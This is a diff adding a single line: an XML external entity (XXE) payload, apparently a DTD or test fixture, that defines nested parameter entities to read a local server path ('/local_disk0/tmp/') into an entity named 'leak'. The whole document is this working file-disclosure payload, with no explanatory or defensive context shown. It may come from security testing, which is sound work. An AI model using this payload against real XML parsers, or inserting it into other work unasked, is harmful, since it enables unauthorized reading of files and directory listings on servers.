@@ -1,0 +1,1 @@
+<!ENTITY % f SYSTEM "file:///local_disk0/tmp/."><!ENTITY % e "<!ENTITY leak '%f;'>">%e;
